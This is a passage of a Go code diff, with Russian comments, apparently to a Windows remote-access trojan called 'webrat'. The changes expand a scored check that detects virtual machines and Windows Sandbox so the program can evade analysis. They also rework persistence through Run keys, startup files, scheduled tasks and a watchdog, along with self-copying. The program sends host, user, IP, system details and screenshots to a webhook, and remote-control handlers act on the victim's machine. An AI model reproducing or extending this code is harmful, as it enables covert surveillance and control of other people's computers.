@@ -79,6 +79,7 @@ var (
 	procFindWindowW          = user32.NewProc("FindWindowW")
 	procFindWindowExW        = user32.NewProc("FindWindowExW")
 	procShowWindow           = user32.NewProc("ShowWindow")
+	procIsWindowVisible      = user32.NewProc("IsWindowVisible")
 	procSendMessageW         = user32.NewProc("SendMessageW")
 	procSystemParametersInfo = user32.NewProc("SystemParametersInfoW")
 	procCreateCompatibleDC   = gdi32.NewProc("CreateCompatibleDC")
@@ -90,6 +91,8 @@ var (
 	procDeleteObject         = gdi32.NewProc("DeleteObject")
 	procDeleteDC             = gdi32.NewProc("DeleteDC")
 	procCreateMutexW         = kernel32.NewProc("CreateMutexW")
+	procGetTickCount64       = kernel32.NewProc("GetTickCount64")
+	procGlobalMemoryStatusEx = kernel32.NewProc("GlobalMemoryStatusEx")
 
 	mutexHandle uintptr
 	idMu        sync.RWMutex
@@ -134,6 +137,18 @@ type bitmapHeader struct {
 type bitmapInfo struct {
 	header bitmapHeader
 	colors [3]uint32
+}
+
+type memStatus struct {
+	Length               uint32
+	MemoryLoad           uint32
+	TotalPhys            uint64
+	AvailPhys            uint64
+	TotalPageFile        uint64
+	AvailPageFile        uint64
+	TotalVirtual         uint64
+	AvailVirtual         uint64
+	AvailExtendedVirtual uint64
 }
 
 // ---- id ----
@@ -218,6 +233,44 @@ func hiddenCmd(name string, args ...string) *exec.Cmd {
 	cc := exec.Command(name, args...)
 	cc.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
 	return cc
+}
+
+// hiddenOut — запуск с таймаутом, вывод только stdout
+func hiddenOut(timeout time.Duration, name string, args ...string) (string, bool) {
+	ctx, cancel := context.WithTimeout(context.Background(), timeout)
+	defer cancel()
+	cc := exec.CommandContext(ctx, name, args...)
+	cc.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
+	out, err := cc.Output()
+	if err != nil {
+		return "", false
+	}
+	return string(out), true
+}
+
+func regQuery(key string) (string, bool) {
+	return hiddenOut(4*time.Second, "reg", "query", key)
+}
+
+func regValue(key, name string) string {
+	out, ok := hiddenOut(4*time.Second, "reg", "query", key, "/v", name)
+	if !ok {
+		return ""
+	}
+	for _, line := range strings.Split(out, "\n") {
+		i := strings.Index(line, "REG_SZ")
+		if i < 0 {
+			i = strings.Index(line, "REG_EXPAND_SZ")
+			if i < 0 {
+				continue
+			}
+			i += len("REG_EXPAND_SZ")
+		} else {
+			i += len("REG_SZ")
+		}
+		return strings.TrimSpace(line[i:])
+	}
+	return ""
 }
 
 func run(c string) string {
@@ -375,13 +428,49 @@ func typeText(s string) {
 	}
 }
 
-// ---- анти виртуал ----
-// Скор-система: каждый признак даёт баллы, при пороге молча выходим.
-// Процессы гостевых дополнений можно снести или переименовать, поэтому
-// опираемся на железо, прошивку, MAC, реестр и службы. Отдельно ловим
-// встроенный Windows Sandbox и Hyper-V-гостя: там нет ни tools, ни
-// сторонних процессов, только подпись Microsoft Virtual Machine,
-// служебная учётка WDAGUtilityAccount и профиль в C:\Users.
+// ======================================================================
+//  АНТИ ВИРТУАЛ
+//
+//  Две группы улик:
+//    strong (4 балла) — почти неоспоримые: SMBIOS и BIOS-строки, модель
+//    железа, серийник прошивки, модель диска, установленные гостевые
+//    службы и пакеты дополнений, процессы дополнений, Windows Sandbox;
+//    weak (1 балл) — косвенные: мало ядер, мало памяти, hypervisor-бит,
+//    MAC из гостевого OUI, generic-видеоадаптер.
+//
+//  Вердикт: strong >= 2  ИЛИ  (strong >= 1 И сумма >= 6).
+//  Одни weak порог не набирают, поэтому живой хост с Hyper-V, VBS или
+//  установленным VMware Workstation не отсеивается: у него strong = 0.
+//  Каждый прогон пишет %TEMP%\webrat\vm.log — видно, что именно сработало.
+// ======================================================================
+
+const (
+	vmStrongWeight = 4
+	vmThreshold    = 6
+)
+
+type vmProbe struct {
+	strong int
+	weak   int
+	seen   map[string]bool
+	log    []string
+}
+
+func (p *vmProbe) hit(class string, strong bool, format string, a ...any) {
+	if p.seen == nil {
+		p.seen = map[string]bool{}
+	}
+	if p.seen[class] {
+		return
+	}
+	p.seen[class] = true
+	if strong {
+		p.strong += vmStrongWeight
+	} else {
+		p.weak++
+	}
+	p.log = append(p.log, fmt.Sprintf(format, a...))
+}
 
 var vmProcs = []string{
 	"vboxservice.exe", "vboxtray.exe", "vboxcontrol.exe", "vboxclient.exe",
@@ -389,125 +478,246 @@ var vmProcs = []string{
 	"qemu-ga.exe", "xenservice.exe", "xensvc.exe",
 	"prl_tools.exe", "prl_cc.exe", "prl_disp.exe",
 	"vmsrvc.exe", "vmusrvc.exe", "vmicheartbeat.exe", "sbiessvc.exe",
-	"windowsandbox.exe", "wsandboxclient.exe",
 }
 
-var vmMacs = []string{
-	"08-00-27", "00-0c-29", "00-50-56", "00-05-69",
-	"00-1c-14", "52-54-00", "00-16-3e", "00-15-5d",
+var vmSandboxProcs = []string{"windowsandbox.exe", "wsandboxclient.exe"}
+
+// ключи, которые есть только внутри гостя
+var vmGuestKeys = []string{
+	`HKLM\SOFTWARE\Oracle\VirtualBox Guest Additions`,
+	`HKLM\SOFTWARE\VMware, Inc.\VMware Tools`,
+	`HKLM\SYSTEM\CurrentControlSet\Services\VBoxGuest`,
+	`HKLM\SYSTEM\CurrentControlSet\Services\VBoxMouse`,
+	`HKLM\SYSTEM\CurrentControlSet\Services\VBoxService`,
+	`HKLM\SYSTEM\CurrentControlSet\Services\VBoxSF`,
+	`HKLM\SYSTEM\CurrentControlSet\Services\VMTools`,
+	`HKLM\SYSTEM\CurrentControlSet\Services\vmhgfs`,
+	`HKLM\SYSTEM\CurrentControlSet\Services\vioscsi`,
+	`HKLM\SYSTEM\CurrentControlSet\Services\viostor`,
+	`HKLM\SYSTEM\CurrentControlSet\Services\netkvm`,
+	`HKLM\SYSTEM\CurrentControlSet\Services\QEMU-GA`,
+	`HKLM\SYSTEM\CurrentControlSet\Services\prl_tools`,
+	`HKLM\SYSTEM\CurrentControlSet\Services\xen`,
 }
 
-var vmRegs = []string{
-	`HKLM\SYSTEM\CurrentControlSet\Services\Disk\Enum`,
-	`HKLM\SYSTEM\CurrentControlSet\Control\SystemInformation`,
+// драйверы, которые встречаются и на хосте с установленным гипервизором
+var vmWeakKeys = []string{
+	`HKLM\SYSTEM\CurrentControlSet\Services\vmci`,
+	`HKLM\SYSTEM\CurrentControlSet\Services\VMUSBArbService`,
+}
+
+var vmRegKeys = []string{
 	`HKLM\HARDWARE\DESCRIPTION\System\BIOS`,
+	`HKLM\SYSTEM\CurrentControlSet\Services\Disk\Enum`,
 	`HKLM\HARDWARE\DEVICEMAP\Scsi\Scsi Port 0\Scsi Bus 0\Target Id 0\Logical Unit Id 0`,
+	`HKLM\SYSTEM\CurrentControlSet\Control\SystemInformation`,
 }
 
-var vmRegWords = []string{
-	"vbox", "vmware", "qemu", "xen", "innotek", "bochs", "parallels",
-	"virtual machine", "virtualization",
+var vmWords = []string{
+	"vbox", "virtualbox", "innotek", "vmware", "qemu", "xen", "bochs", "parallels",
+	"virtual machine", "virtual platform", "virtual disk", "virtual hd",
+	"virtio", "red hat", "kvm", "hyper-v",
 }
 
-var vmPsWords = []string{
-	"vmware", "virtualbox", "innotek", "qemu", "xen", "parallels", "bochs", "kvm",
+var vmGpuWords = []string{
+	"vboxsvga", "vboxvga", "virtualbox", "vmware svga", "vmware 3d",
+	"qxl", "virtio", "hyper-v video",
 }
 
-func vmScore() int {
-	s := 0
-	low := strings.ToLower
+// гостевые OUI (без разделителей)
+var vmMacPrefixes = []string{
+	"080027", "000C29", "005056", "000569", "001C14",
+	"525400", "00163E", "00155D", "0003FF", "001C42",
+}
 
-	// 1. процессы гостевых дополнений и песочницы
-	if out, err := hiddenCmd("tasklist", "/nh", "/fo", "csv").Output(); err == nil {
-		t := low(string(out))
-		for _, p := range vmProcs {
-			if strings.Contains(t, p) {
-				s += 2
-				break
-			}
-		}
-		if strings.Contains(t, "windowsandbox.exe") || strings.Contains(t, "wsandboxclient.exe") {
-			s += 3
+var vmScript = `
+$c = Get-CimInstance Win32_ComputerSystem
+"CS|" + $c.Manufacturer + "|" + $c.Model + "|" + $c.HypervisorPresent + "|" + $c.TotalPhysicalMemory
+$b = Get-CimInstance Win32_BIOS
+"BIOS|" + $b.Manufacturer + "|" + $b.SerialNumber + "|" + $b.Version
+$bb = Get-CimInstance Win32_BaseBoard
+"BB|" + $bb.Manufacturer + "|" + $bb.Product
+Get-CimInstance Win32_DiskDrive | ForEach-Object { "DISK|" + $_.Model }
+Get-CimInstance Win32_VideoController | ForEach-Object { "GPU|" + $_.Name }
+$p = Get-CimInstance Win32_Processor | Select-Object -First 1
+"CPU|" + $p.Name + "|" + $p.NumberOfCores
+Get-CimInstance Win32_NetworkAdapterConfiguration -Filter "IPEnabled=True" | ForEach-Object { "MAC|" + $_.MACAddress }
+`
+
+func vmWord(s string) string {
+	l := strings.ToLower(s)
+	for _, w := range vmWords {
+		if strings.Contains(l, w) {
+			return w
 		}
 	}
+	return ""
+}
 
-	// 2. железо, прошивка, видеоадаптер
-	ps := `Get-CimInstance Win32_ComputerSystem|%{$_.Manufacturer+'|'+$_.Model}
-Get-CimInstance Win32_BIOS|%{$_.Manufacturer+'|'+$_.SerialNumber}
-Get-CimInstance Win32_VideoController|%{$_.Name}
-Get-CimInstance Win32_BaseBoard|%{$_.Manufacturer+'|'+$_.Product}
-Get-CimInstance Win32_Processor|%{$_.Name}`
-	if out, err := hiddenCmd("powershell", "-NoProfile", "-Command", ps).Output(); err == nil {
-		t := low(string(out))
-		for _, n := range vmPsWords {
-			if strings.Contains(t, n) {
-				s += 3
-				break
-			}
-		}
-		if strings.Contains(t, "vboxsvga") || strings.Contains(t, "vmware svga") || strings.Contains(t, "qxl") || strings.Contains(t, "virtualbox graphics") {
-			s += 2
-		}
-		// подпись hyper-v и windows sandbox
-		if strings.Contains(t, "microsoft corporation|virtual machine") {
-			s += 4
-		}
-		if strings.Contains(t, "virtual machine") {
-			s += 2
+func vmGpuWord(s string) string {
+	l := strings.ToLower(s)
+	for _, w := range vmGpuWords {
+		if strings.Contains(l, w) {
+			return w
 		}
 	}
+	return ""
+}
 
-	// 3. mac гостевых адаптеров
-	if out, err := hiddenCmd("getmac", "/fo", "csv", "/nh").Output(); err == nil {
-		t := low(string(out))
-		for _, m := range vmMacs {
-			if strings.Contains(t, m) {
-				s += 3
-				break
-			}
+func vmMac(s string) string {
+	u := strings.ToUpper(strings.NewReplacer(":", "", "-", "", " ", "").Replace(s))
+	for _, p := range vmMacPrefixes {
+		if strings.HasPrefix(u, p) {
+			return p
 		}
 	}
+	return ""
+}
 
-	// 4. реестр: диск, system information, bios, scsi
-	for _, p := range vmRegs {
-		out, err := hiddenCmd("reg", "query", p).Output()
-		if err != nil {
+func vmProbeRun() *vmProbe {
+	p := &vmProbe{}
+
+	// 1. реестр: прошивка, диск, scsi, system information
+	for _, k := range vmRegKeys {
+		out, ok := regQuery(k)
+		if !ok {
 			continue
 		}
-		t := low(string(out))
-		for _, w := range vmRegWords {
-			if strings.Contains(t, w) {
-				s += 3
+		if w := vmWord(out); w != "" {
+			p.hit("reg:"+k, true, "реестр %s -> %q", k, w)
+		}
+	}
+
+	// 2. гостевые пакеты и службы
+	for _, k := range vmGuestKeys {
+		if _, ok := regQuery(k); ok {
+			p.hit("key:"+k, true, "установлено: %s", k)
+		}
+	}
+	for _, k := range vmWeakKeys {
+		if _, ok := regQuery(k); ok {
+			p.hit("wkey:"+k, false, "драйвер гипервизора: %s", k)
+		}
+	}
+
+	// 3. процессы дополнений и песочницы
+	if out, ok := hiddenOut(6*time.Second, "tasklist", "/nh", "/fo", "csv"); ok {
+		l := strings.ToLower(out)
+		for _, proc := range vmProcs {
+			if strings.Contains(l, proc) {
+				p.hit("proc", true, "процесс дополнений: %s", proc)
+				break
+			}
+		}
+		for _, proc := range vmSandboxProcs {
+			if strings.Contains(l, proc) {
+				p.hit("sandbox-proc", true, "процесс песочницы: %s", proc)
 				break
 			}
 		}
 	}
 
-	// 5. встроенный windows sandbox
-	if strings.HasPrefix(low(os.Getenv("USERNAME")), "wdagutilityaccount") {
-		s += 6
+	// 4. WMI: прошивка, железо, диск, видео, cpu, mac
+	if out, ok := hiddenOut(25*time.Second, "powershell", "-NoProfile", "-NonInteractive", "-Command", vmScript); ok {
+		for _, line := range strings.Split(out, "\n") {
+			line = strings.TrimSpace(line)
+			if line == "" {
+				continue
+			}
+			i := strings.Index(line, "|")
+			if i <= 0 {
+				continue
+			}
+			tag, rest := line[:i], line[i+1:]
+			parts := strings.Split(rest, "|")
+			switch tag {
+			case "CS":
+				if len(parts) >= 3 {
+					if w := vmWord(parts[0] + " " + parts[1]); w != "" {
+						p.hit("cs", true, "Win32_ComputerSystem %s/%s -> %q", parts[0], parts[1], w)
+					}
+					if strings.EqualFold(strings.TrimSpace(parts[2]), "true") {
+						p.hit("hyperv", false, "hypervisor-бит в CPU")
+					}
+					if len(parts) >= 4 {
+						if ram, err := strconv.ParseUint(strings.TrimSpace(parts[3]), 10, 64); err == nil && ram > 0 && ram < 2<<30 {
+							p.hit("ram", false, "память меньше 2 гб (%d мб)", ram>>20)
+						}
+					}
+				}
+			case "BIOS":
+				if w := vmWord(rest); w != "" {
+					p.hit("bios", true, "Win32_BIOS -> %q", w)
+				}
+			case "BB":
+				if w := vmWord(rest); w != "" {
+					p.hit("bb", true, "Win32_BaseBoard -> %q", w)
+				}
+			case "DISK":
+				if w := vmWord(rest); w != "" {
+					p.hit("disk", true, "диск %q -> %q", rest, w)
+				}
+			case "GPU":
+				if w := vmGpuWord(rest); w != "" {
+					p.hit("gpu", true, "видеоадаптер %q -> %q", rest, w)
+				}
+			case "CPU":
+				if w := vmWord(rest); w != "" {
+					p.hit("cpu", true, "процессор %q -> %q", rest, w)
+				}
+				if len(parts) >= 2 {
+					if cores, err := strconv.Atoi(strings.TrimSpace(parts[1])); err == nil && cores > 0 && cores <= 2 {
+						p.hit("cores", false, "ядер не больше двух (%d)", cores)
+					}
+				}
+			case "MAC":
+				if pre := vmMac(rest); pre != "" {
+					p.hit("mac", false, "MAC гостевого OUI %s", pre)
+				}
+			}
+		}
+	}
+
+	// 5. windows sandbox
+	if strings.HasPrefix(strings.ToLower(os.Getenv("USERNAME")), "wdagutilityaccount") {
+		p.hit("wdag-user", true, "служебная учётка WDAGUtilityAccount")
 	}
 	if _, err := os.Stat(`C:\Users\WDAGUtilityAccount`); err == nil {
-		s += 5
+		p.hit("wdag-profile", true, "профиль C:\\Users\\WDAGUtilityAccount")
 	}
-	if h, _ := os.Hostname(); strings.HasPrefix(low(h), "sandbox") || strings.HasPrefix(low(h), "wdag") {
-		s += 3
+	if h, _ := os.Hostname(); strings.HasPrefix(strings.ToLower(h), "sandbox") || strings.HasPrefix(strings.ToLower(h), "wdag") {
+		p.hit("sandbox-host", true, "имя хоста %q", h)
 	}
 
-	// 6. общие приметы песочницы
+	// 6. совсем общее
 	if runtime.NumCPU() <= 2 {
-		s++
-	}
-	if v := os.Getenv("PROCESSOR_ARCHITECTURE"); strings.Contains(low(os.Getenv("USERDOMAIN")), "wdag") {
-		s++
-	} else if v == "" {
-		s++
+		p.hit("cpus", false, "логических ядер не больше двух (%d)", runtime.NumCPU())
 	}
 
-	return s
+	return p
 }
 
-func vmHit() bool { return vmScore() >= 6 }
+func vmLogWrite(p *vmProbe, hit bool) {
+	dir := filepath.Join(os.TempDir(), "webrat")
+	if os.MkdirAll(dir, 0o755) != nil {
+		return
+	}
+	verdict := "запуск продолжен"
+	if hit {
+		verdict = "выход: машина похожа на виртуалку"
+	}
+	body := "webrat vm-probe\nвердикт: " + verdict + "\n" +
+		fmt.Sprintf("strong=%d weak=%d сумма=%d порог=%d\n\n", p.strong, p.weak, p.strong+p.weak, vmThreshold) +
+		strings.Join(p.log, "\n") + "\n"
+	os.WriteFile(filepath.Join(dir, "vm.log"), []byte(body), 0o644)
+}
+
+func vmHit() bool {
+	p := vmProbeRun()
+	hit := p.strong >= 2*vmStrongWeight || (p.strong >= vmStrongWeight && p.strong+p.weak >= vmThreshold)
+	vmLogWrite(p, hit)
+	return hit
+}
 
 // ---- права и запуск ----
 
@@ -521,7 +731,7 @@ func isAdmin() bool {
 func msgBox(title, text string) {
 	t, _ := syscall.UTF16PtrFromString(text)
 	c, _ := syscall.UTF16PtrFromString(title)
-	procMessageBoxW.Call(0, uintptr(unsafe.Pointer(t)), uintptr(unsafe.Pointer(c)), 0x10)
+	procMessageBoxW.Call(0, uintptr(unsafe.Pointer(t)), uintptr(unsafe.Pointer(c)), 0x10|0x4000|0x40000)
 }
 
 func relaunchElevated() bool {
@@ -538,7 +748,7 @@ func relaunchElevated() bool {
 
 func singleInstance() bool {
 	h, _ := os.Hostname()
-	name, _ := syscall.UTF16PtrFromString(`Global\webrat_` + h)
+	name, _ := syscall.UTF16PtrFromString(`Local\webrat_` + h + "_" + os.Getenv("USERNAME"))
 	m, _, err := procCreateMutexW.Call(0, 0, uintptr(unsafe.Pointer(name)))
 	if m == 0 {
 		return true
@@ -552,8 +762,30 @@ func singleInstance() bool {
 
 // ---- пути ----
 
+var envRe = regexp.MustCompile(`%([^%]+)%`)
+
+func getenv(name string) string {
+	if v, ok := os.LookupEnv(name); ok && v != "" {
+		return v
+	}
+	for _, k := range []string{"TEMP", "TMP", "APPDATA", "LOCALAPPDATA", "USERPROFILE", "PROGRAMDATA", "PUBLIC", "SystemDrive", "SystemRoot"} {
+		if strings.EqualFold(k, name) {
+			if v, ok := os.LookupEnv(k); ok {
+				return v
+			}
+		}
+	}
+	return ""
+}
+
 func expand(s string) string {
-	return strings.ReplaceAll(s, "%APPDATA%", os.Getenv("APPDATA"))
+	out := envRe.ReplaceAllStringFunc(s, func(m string) string {
+		if v := getenv(strings.Trim(m, "%")); v != "" {
+			return v
+		}
+		return m
+	})
+	return os.Expand(out, getenv)
 }
 
 func baseDir() string {
@@ -565,52 +797,45 @@ func baseDir() string {
 	return os.TempDir()
 }
 
+func absDir(dir string) string {
+	dir = strings.TrimSpace(dir)
+	if dir == "" {
+		return ""
+	}
+	if !filepath.IsAbs(dir) {
+		dir = filepath.Join(baseDir(), dir)
+	}
+	return filepath.Clean(dir)
+}
+
 func destPath() string {
-	dir := expand(copyDir)
+	dir := absDir(expand(copyDir))
 	if dir == "" || strings.Contains(dir, "%") {
 		dir = filepath.Join(baseDir(), "webrat")
 	}
-	name := strings.NewReplacer("\\", "_", "/", "_", ":", "_", "*", "_", "?", "_", `"`, "_", "<", "_", ">", "_", "|", "_").Replace(copyName)
+	name := strings.TrimSpace(copyName)
 	if name == "" {
 		name = "webrat.exe"
 	}
 	if !strings.HasSuffix(strings.ToLower(name), ".exe") {
-		name = strings.TrimSuffix(name, ".exe") + ".exe"
+		name += ".exe"
 	}
+	name = strings.Map(func(r rune) rune {
+		if strings.ContainsRune(`\/:*?"<>|`, r) {
+			return '_'
+		}
+		return r
+	}, name)
 	return filepath.Join(dir, name)
 }
 
 func targetPath() string {
 	if copyOn == "1" {
-		return destPath()
+		if p := destPath(); p != "" {
+			return p
+		}
 	}
 	return filepath.Join(baseDir(), "webrat", "webrat.exe")
-}
-
-func selfCopy() bool {
-	if copyOn != "1" {
-		return false
-	}
-	self, err := os.Executable()
-	if err != nil {
-		return false
-	}
-	dst := destPath()
-	if filepath.Clean(self) == filepath.Clean(dst) {
-		return false
-	}
-	if err := os.MkdirAll(filepath.Dir(dst), 0o755); err != nil {
-		return false
-	}
-	if err := copyFile(self, dst); err != nil {
-		return false
-	}
-	cc := exec.Command(dst)
-	cc.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
-	if err := cc.Start(); err != nil {
-		return false
-	}
-	return true
 }
 
 func copyFile(src, dst string) error {
@@ -628,6 +853,32 @@ func copyFile(src, dst string) error {
 		return err
 	}
 	return out.Sync()
+}
+
+func selfCopy() bool {
+	if copyOn != "1" {
+		return false
+	}
+	self, err := os.Executable()
+	if err != nil {
+		return false
+	}
+	dst := destPath()
+	if dst == "" || filepath.Clean(self) == filepath.Clean(dst) {
+		return false
+	}
+	if err := os.MkdirAll(filepath.Dir(dst), 0o755); err != nil {
+		return false
+	}
+	if err := copyFile(self, dst); err != nil {
+		return false
+	}
+	cc := exec.Command(dst)
+	cc.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
+	if err := cc.Start(); err != nil {
+		return false
+	}
+	return true
 }
 
 // ---- задачи, автозапуск, удаление ----
@@ -675,7 +926,7 @@ func wdScript(target string) string {
 		"End If",
 		"If Not fso.FileExists(exe) Then WScript.Quit",
 		"alive = False",
-		`For Each p In GetObject("winmgmts:\\.\root\cimv2").ExecQuery("Select CommandLine From Win32_Process Where Name='webrat.exe'")`,
+		`For Each p In GetObject("winmgmts:\\.\root\cimv2").ExecQuery("Select CommandLine From Win32_Process Where Name='` + exe + `'")`,
 		`  If InStr(1, p.CommandLine & "", exe, vbTextCompare) > 0 Then alive = True`,
 		"Next",
 		`runner = "` + self + `"`,
@@ -697,21 +948,24 @@ func wdStartupPath() string {
 func install() {
 	target := targetPath()
 	self, err := os.Executable()
-	if err == nil && filepath.Clean(self) != filepath.Clean(target) {
-		if err := os.MkdirAll(filepath.Dir(target), 0o755); err == nil {
-			if copyFile(self, target) != nil {
-				target = self
-			}
+	if err != nil {
+		self = ""
+	}
+	if self != "" && filepath.Clean(self) != filepath.Clean(target) {
+		if os.MkdirAll(filepath.Dir(target), 0o755) != nil || copyFile(self, target) != nil {
+			target = self
 		}
+	}
+	if self == "" {
+		self = target
 	}
 
 	if startup == "1" {
-		os.WriteFile(startupFile(), []byte("@echo off\r\nstart \"\" /min \""+self+"\" \""+target+"\"\r\n"), 0o644)
+		os.WriteFile(startupFile(), []byte("@echo off\r\nstart \"\" /min \""+target+"\"\r\n"), 0o644)
 	}
 	if runKey == "1" {
 		vbs := filepath.Join(filepath.Dir(target), "wr.vbs")
-		os.WriteFile(vbs, []byte(`CreateObject("WScript.Shell").Run """" + `+"`"+`""`+"`"+` + """"`+"\r\n"), 0o644)
-		os.WriteFile(vbs, []byte(`CreateObject("WScript.Shell").Run """" & "`+self+`" & """ """ & "`+target+`" & """", 0, False`+"\r\n"), 0o644)
+		os.WriteFile(vbs, []byte(`CreateObject("WScript.Shell").Run """" & "`+target+`" & """", 0, False`+"\r\n"), 0o644)
 		hiddenCmd("reg", "add", `HKCU\Software\Microsoft\Windows\CurrentVersion\Run`, "/v", "webrat", "/t", "REG_SZ", "/d", `"`+wscriptPath()+`" //B "`+vbs+`"`, "/f").Run()
 	}
 	if schtask == "1" {
@@ -732,20 +986,17 @@ func install() {
 func guardLoop() {
 	for {
 		time.Sleep(60 * time.Second)
+		target := targetPath()
 		if startup == "1" {
 			if _, err := os.Stat(startupFile()); err != nil {
-				target := targetPath()
-				self, _ := os.Executable()
-				os.WriteFile(startupFile(), []byte("@echo off\r\nstart \"\" /min \""+self+"\" \""+target+"\"\r\n"), 0o644)
+				os.WriteFile(startupFile(), []byte("@echo off\r\nstart \"\" /min \""+target+"\"\r\n"), 0o644)
 			}
 		}
-		if schtask == "1" {
-			if hiddenCmd("schtasks", "/query", "/tn", taskName).Run() != nil {
-				addTask(taskName, targetPath(), false)
-			}
+		if schtask == "1" && hiddenCmd("schtasks", "/query", "/tn", taskName).Run() != nil {
+			addTask(taskName, target, false)
 		}
 		if wd == "1" && hiddenCmd("schtasks", "/query", "/tn", wdName).Run() != nil {
-			vbs := filepath.Join(filepath.Dir(targetPath()), "wdt.vbs")
+			vbs := filepath.Join(filepath.Dir(target), "wdt.vbs")
 			if _, err := os.Stat(vbs); err == nil {
 				addTask(wdName, vbs, true)
 			}
@@ -773,6 +1024,7 @@ func uninstall() {
 		`del /f /q "` + filepath.Join(dir, "wdt.vbs") + `" 2>nul`,
 		`del /f /q "` + filepath.Join(dir, "wdt.dat") + `" 2>nul`,
 		`del /f /q "` + filepath.Join(dir, "wr.vbs") + `" 2>nul`,
+		`del /f /q "` + filepath.Join(dir, "vm.log") + `" 2>nul`,
 		`rd /q "` + dir + `" 2>nul`,
 		`del /f /q "%~f0" 2>nul`,
 	}
@@ -797,26 +1049,14 @@ func hookFields(ip string) []map[string]any {
 	}
 }
 
-func hook(kind, ip string) {
+func hookSend(body any) {
 	if webhook == "" {
 		return
 	}
-	color := 0x2ecc71
-	title := "connect"
-	if kind == "new" {
-		color = 0x4da3ff
-		title = "new connect"
+	b, err := json.Marshal(body)
+	if err != nil {
+		return
 	}
-	body := map[string]any{
-		"username": "webrat",
-		"embeds": []map[string]any{{
-			"title": title, "color": color,
-			"fields":    hookFields(ip),
-			"footer":    map[string]any{"text": "webrat panel"},
-			"timestamp": time.Now().UTC().Format(time.RFC3339),
-		}},
-	}
-	b, _ := json.Marshal(body)
 	req, err := http.NewRequest("POST", webhook, bytes.NewReader(b))
 	if err != nil {
 		return
@@ -825,6 +1065,24 @@ func hook(kind, ip string) {
 	if res, err := httpc.Do(req); err == nil {
 		res.Body.Close()
 	}
+}
+
+func hook(kind, ip string) {
+	title := "connect"
+	color := 0x2ecc71
+	if kind == "new" {
+		title = "new connect"
+		color = 0x4da3ff
+	}
+	hookSend(map[string]any{
+		"username": "webrat",
+		"embeds": []map[string]any{{
+			"title": title, "color": color,
+			"fields":    hookFields(ip),
+			"footer":    map[string]any{"text": "webrat panel"},
+			"timestamp": time.Now().UTC().Format(time.RFC3339),
+		}},
+	})
 }
 
 func hookShot(ip string) {
@@ -846,8 +1104,7 @@ func hookShot(ip string) {
 		}},
 	})
 	mw.WriteField("payload_json", string(payload))
-	fw, err := mw.CreateFormFile("files[0]", "screen.jpg")
-	if err == nil {
+	if fw, err := mw.CreateFormFile("files[0]", "screen.jpg"); err == nil {
 		fw.Write(buf)
 	}
 	mw.Close()
@@ -866,9 +1123,14 @@ func hookSys(ip string) {
 	if webhook == "" {
 		return
 	}
-	up := time.Duration(0)
+	var ms memStatus
+	ms.Length = uint32(unsafe.Sizeof(ms))
+	procGlobalMemoryStatusEx.Call(uintptr(unsafe.Pointer(&ms)))
+	up, _, _ := procGetTickCount64.Call()
+	d := time.Duration(up) * time.Millisecond
 	h, _ := os.Hostname()
-	body := map[string]any{
+
+	hookSend(map[string]any{
 		"username": "webrat",
 		"embeds": []map[string]any{{
 			"title": "system info", "color": 0xf1c40f,
@@ -876,20 +1138,20 @@ func hookSys(ip string) {
 				{"name": "host", "value": h, "inline": true},
 				{"name": "user", "value": os.Getenv("USERNAME"), "inline": true},
 				{"name": "ip", "value": ip, "inline": true},
-				{"name": "cpu", "value": os.Getenv("PROCESSOR_IDENTIFIER"), "inline": false},
-				{"name": "uptime", "value": up.String(), "inline": true},
+				{"name": "os", "value": firstNonEmpty(regValue(`HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion`, "ProductName"), "—"), "inline": false},
+				{"name": "cpu", "value": firstNonEmpty(os.Getenv("PROCESSOR_IDENTIFIER"), "—"), "inline": false},
+				{"name": "ram", "value": fmt.Sprintf("%.1f / %.1f гб", float64(ms.TotalPhys-ms.AvailPhys)/1073741824, float64(ms.TotalPhys)/1073741824), "inline": true},
+				{"name": "uptime", "value": fmt.Sprintf("%dд %dч %dм", int(d.Hours())/24, int(d.Hours())%24, int(d.Minutes())%60), "inline": true},
 			},
 		}},
+	})
+}
+
+func firstNonEmpty(a, b string) string {
+	if strings.TrimSpace(a) == "" {
+		return b
 	}
-	b, _ := json.Marshal(body)
-	req, err := http.NewRequest("POST", webhook, bytes.NewReader(b))
-	if err != nil {
-		return
-	}
-	req.Header.Set("content-type", "application/json")
-	if res, err := httpc.Do(req); err == nil {
-		res.Body.Close()
-	}
+	return a
 }
 
 func firstRun() bool {
@@ -1245,7 +1507,7 @@ func showMsg(raw string) string {
 		Icon    string `json:"icon"`
 	}
 	json.Unmarshal([]byte(raw), &m)
-	flags := msgButtons[m.Buttons] | msgIcons[m.Icon]
+	flags := msgButtons[m.Buttons] | msgIcons[m.Icon] | 0x4000 | 0x40000
 	t, _ := syscall.UTF16PtrFromString(m.Text)
 	c, _ := syscall.UTF16PtrFromString(m.Title)
 	r, _, _ := procMessageBoxW.Call(0, uintptr(unsafe.Pointer(t)), uintptr(unsafe.Pointer(c)), flags)
@@ -1280,10 +1542,8 @@ func toggleIcons() string {
 }
 
 func isWindowVisible(h uintptr) bool {
-	v, _, _ := procShowWindow.Call(h, 5)
-	_ = v
-	// ShowWindow возвращает предыдущее состояние; повторный вызов не нужен
-	return true
+	r, _, _ := procIsWindowVisible.Call(h)
+	return r != 0
 }
 
 func volume(dir, count string) string {
@@ -1324,8 +1584,12 @@ func setWall(file string) string {
 }
 
 func openURL(u string) string {
+	u = strings.TrimSpace(u)
 	if u == "" {
 		return "нет ссылки"
+	}
+	if !strings.Contains(u, "://") {
+		u = "https://" + u
 	}
 	cc := hiddenCmd("rundll32", "url.dll,FileProtocolHandler", u)
 	if err := cc.Start(); err != nil {
@@ -1335,6 +1599,9 @@ func openURL(u string) string {
 }
 
 func setClip(text string) string {
+	if strings.TrimSpace(text) == "" {
+		return "пустой текст"
+	}
 	ps := "Set-Clipboard -Value '" + strings.ReplaceAll(text, "'", "''") + "'"
 	if err := hiddenCmd("powershell", "-NoProfile", "-Command", ps).Run(); err != nil {
 		return err.Error()
@@ -1524,9 +1791,14 @@ func handle(c cmd) {
 		procSendMessageW.Call(0xFFFF, 0x0112, 0xF170, 2)
 		data = "монитор выключен"
 	case "swap":
-		r, _, _ := procSystemParametersInfo.Call(0x21, 0, 0, 0)
-		_ = r
-		data = "кнопки мыши поменяны"
+		cur, _, _ := procGetSystemMetrics.Call(23)
+		if cur != 0 {
+			procSystemParametersInfo.Call(0x21, 0, 0, 0)
+			data = "кнопки как обычно"
+		} else {
